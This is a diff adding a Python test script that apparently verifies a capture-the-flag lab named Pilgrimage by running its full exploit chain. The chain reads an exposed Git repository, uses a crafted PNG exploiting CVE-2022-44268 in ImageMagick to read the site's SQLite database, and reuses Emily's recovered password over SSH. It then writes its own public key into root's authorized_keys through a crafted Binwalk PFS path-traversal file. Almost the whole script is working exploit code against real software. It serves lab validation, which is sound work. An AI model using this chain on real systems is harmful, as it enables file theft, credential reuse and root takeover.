@@ -1,0 +1,187 @@
+#!/usr/bin/env python3
+"""Independent player E2E: Git disclosure -> ImageMagick file read -> SSH -> Binwalk root."""
+from __future__ import annotations
+
+import os
+import re
+import sqlite3
+import struct
+import subprocess
+import tempfile
+import time
+import zlib
+from pathlib import Path
+from urllib.parse import urlparse, parse_qs
+
+import requests
+
+BASE = os.environ.get("TARGET_URL", "http://pilgrimage.ttp").rstrip("/")
+EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"].strip()
+EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"].strip()
+SSH_OPTIONS = [
+    "-o", "StrictHostKeyChecking=no",
+    "-o", "UserKnownHostsFile=/dev/null",
+    "-o", "LogLevel=ERROR",
+    "-o", "ConnectTimeout=4",
+]
+
+
+def png_chunk(kind: bytes, data: bytes) -> bytes:
+    crc = zlib.crc32(kind + data) & 0xFFFFFFFF
+    return struct.pack(">I", len(data)) + kind + data + struct.pack(">I", crc)
+
+
+def make_png(profile_path: str | None = None) -> bytes:
+    png = bytearray(bytes.fromhex("89504e470d0a1a0a"))
+    png += png_chunk(b"IHDR", struct.pack(">IIBBBBB", 1, 1, 8, 6, 0, 0, 0))
+    if profile_path is not None:
+        png += png_chunk(b"tEXt", b"profile\0" + profile_path.encode())
+    png += png_chunk(b"IDAT", zlib.compress(bytes.fromhex("00000000ff")))
+    png += png_chunk(b"IEND", b"")
+    return bytes(png)
+
+
+def upload_image(data: bytes, filename: str) -> bytes:
+    response = requests.post(
+        BASE + "/",
+        files={"toConvert": (filename, data, "image/png")},
+        allow_redirects=False,
+        timeout=30,
+    )
+    if response.status_code not in (301, 302, 303):
+        raise AssertionError(f"Image upload did not redirect: {response.status_code} {response.text[:300]}")
+    location = response.headers.get("Location", "")
+    parsed = urlparse(location)
+    result_url = parse_qs(parsed.query).get("message", [None])[0]
+    if not result_url:
+        raise AssertionError(f"Image upload redirect did not contain a result URL: {location}")
+    result_path = urlparse(result_url).path
+    downloaded = requests.get(BASE + result_path, timeout=20)
+    downloaded.raise_for_status()
+    if not downloaded.content.startswith(bytes.fromhex("89504e470d0a1a0a")):
+        raise AssertionError("ImageMagick output is not a PNG")
+    return downloaded.content
+
+
+def recover_profile(png_data: bytes) -> bytes:
+    if not png_data.startswith(bytes.fromhex("89504e470d0a1a0a")):
+        raise AssertionError("ImageMagick output has an invalid PNG signature")
+    offset = 8
+    while offset + 12 <= len(png_data):
+        size = struct.unpack(">I", png_data[offset:offset + 4])[0]
+        kind = png_data[offset + 4:offset + 8]
+        payload = png_data[offset + 8:offset + 8 + size]
+        offset += size + 12
+        if kind != b"zTXt" or b"\0" not in payload:
+            continue
+        keyword, rest = payload.split(b"\0", 1)
+        if not keyword.startswith(b"Raw profile type") or len(rest) < 2 or rest[0] != 0:
+            continue
+        try:
+            text = zlib.decompress(rest[1:]).decode("ascii", "ignore")
+            lines = text.splitlines()
+            hex_lines = [line.strip() for line in lines[2:] if re.fullmatch(r"[0-9a-fA-F ]+", line.strip())]
+            raw = bytes.fromhex("".join(hex_lines))
+            if raw.startswith(b"SQLite format 3\0"):
+                return raw
+        except (ValueError, zlib.error):
+            continue
+    raise AssertionError("CVE-2022-44268 did not return the requested SQLite file in Raw profile metadata")
+
+
+def ssh_emily(password: str, command: str) -> str:
+    result = subprocess.run(
+        ["sshpass", "-p", password, "ssh", *SSH_OPTIONS, "emily@pilgrimage.ttp", command],
+        text=True, capture_output=True, timeout=20,
+    )
+    if result.returncode:
+        raise AssertionError(f"SSH as emily failed: {result.stderr.strip()}")
+    return result.stdout.strip()
+
+
+def main() -> None:
+    for name, value in (("User", EXPECTED_USER), ("Root", EXPECTED_ROOT)):
+        if not re.fullmatch(r"TTP\{[a-z2-7]{16}\}", value):
+            raise SystemExit(f"{name} Flag format is invalid")
+
+    print("[1/5] Confirm the exposed Git repository is real and readable")
+    head = requests.get(BASE + "/.git/HEAD", timeout=15)
+    head.raise_for_status()
+    assert head.text.strip() == "ref: refs/heads/master", head.text
+    config = requests.get(BASE + "/.git/config", timeout=15)
+    config.raise_for_status()
+    assert "[core]" in config.text
+    packs = requests.get(BASE + "/.git/objects/info/packs", timeout=15)
+    packs.raise_for_status()
+    print("PASS: .git/HEAD, config and object pack index are served")
+
+    print("[2/5] Upload a PNG carrying a CVE-2022-44268 profile read request")
+    output = upload_image(make_png("/var/db/pilgrimage"), "database-probe.png")
+    database_bytes = recover_profile(output)
+    with tempfile.TemporaryDirectory() as temporary:
+        database_path = Path(temporary) / "pilgrimage.sqlite"
+        database_path.write_bytes(database_bytes)
+        connection = sqlite3.connect(database_path)
+        try:
+            password_row = connection.execute(
+                "SELECT password FROM users WHERE username = ?", ("emily",)
+            ).fetchone()
+        finally:
+            connection.close()
+    if not password_row or not password_row[0]:
+        raise AssertionError("Recovered SQLite database did not contain Emily's password")
+    password = password_row[0]
+    print("PASS: original ImageMagick binary returned the live SQLite database")
+
+    print("[3/5] Reuse the recovered database credential against real OpenSSH")
+    identity = ssh_emily(password, "id -un")
+    assert identity == "emily", identity
+    user_flag = ssh_emily(password, "cat /home/emily/user.txt")
+    assert user_flag == EXPECTED_USER, "User Flag mismatch"
+    print("PASS: SSH authentication and User Flag")
+
+    print("[4/5] Place a PFS traversal image in the watched upload directory")
+    with tempfile.TemporaryDirectory() as temporary:
+        root = Path(temporary)
+        private_key = root / "root_key"
+        public_key = root / "root_key.pub"
+        subprocess.run(
+            ["ssh-keygen", "-q", "-t", "rsa", "-b", "4096", "-N", "", "-f", str(private_key)],
+            check=True, timeout=30,
+        )
+        header = bytes.fromhex(
+            "5046532f302e390000000000000001002e2e2f2e2e2f2e2e2f2e7373682f617574686f72697a65645f6b657973"
+            "00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000034120000a0000000c100002e"
+        )
+        payload = root / "binwalk-pfs.png"
+        payload.write_bytes(make_png() + header + public_key.read_bytes())
+        uploaded = subprocess.run(
+            [
+                "sshpass", "-p", password, "scp", *SSH_OPTIONS,
+                str(payload), "emily@pilgrimage.ttp:/var/www/pilgrimage.htb/shrunk/ttp-pfs-root.png",
+            ],
+            text=True, capture_output=True, timeout=30,
+        )
+        if uploaded.returncode:
+            raise AssertionError(f"PFS upload failed: {uploaded.stderr.strip()}")
+
+        print("[5/5] Wait for the real root watcher and verify root SSH")
+        deadline = time.monotonic() + 45
+        last_error = ""
+        while time.monotonic() < deadline:
+            result = subprocess.run(
+                ["ssh", "-i", str(private_key), *SSH_OPTIONS, "root@pilgrimage.ttp", "cat /root/root.txt"],
+                text=True, capture_output=True, timeout=8,
+            )
+            if result.returncode == 0:
+                assert result.stdout.strip() == EXPECTED_ROOT, "Root Flag mismatch"
+                print("PASS: root-owned Binwalk watcher -> PFS traversal -> Root Flag")
+                print("Pilgrimage full-chain E2E passed.")
+                return
+            last_error = result.stderr.strip()
+            time.sleep(1)
+        raise AssertionError(f"Root SSH key was not installed by the Binwalk watcher: {last_error}")
+
+
+if __name__ == "__main__":
+    main()
